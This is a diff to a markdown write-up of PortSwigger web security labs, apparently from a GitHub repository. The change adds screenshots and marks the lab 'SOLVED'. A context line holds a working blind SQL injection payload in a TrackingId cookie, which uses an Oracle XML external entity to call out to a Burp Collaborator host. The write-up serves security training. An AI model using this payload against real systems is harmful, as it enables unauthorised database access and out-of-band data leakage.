@@ -1107,10 +1107,18 @@
 
 - `TrackingId=x'+UNION+SELECT+EXTRACTVALUE(xmltype('<%3fxml+version%3d"1.0"+encoding%3d"UTF-8"%3f><!DOCTYPE+root+[+<!ENTITY+%25+remote+SYSTEM+"http%3a//BURP-COLLABORATOR-SUBDOMAIN/">+%25remote%3b]>'),'/l')+FROM+dual--`
 
-![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/e7158f84-62eb-4637-b708-268f196f0099)
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/17d56e1b-6ea9-4309-ade4-510346bbe671)
 
 > **Right-click** and select `Insert Collaborator payload` to insert a **Burp Collaborator** subdomain where indicated in the modified `TrackingId` cookie.
 
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/07bf166d-9558-4151-a311-0d796c9db7a5)
+
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/d1b97366-3ab6-4b1c-8087-495f82feaacd)
+
+> SOLVED
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/1061bbb7-c76b-4605-81ee-7bd4c51b35f0)
 
 
 ***
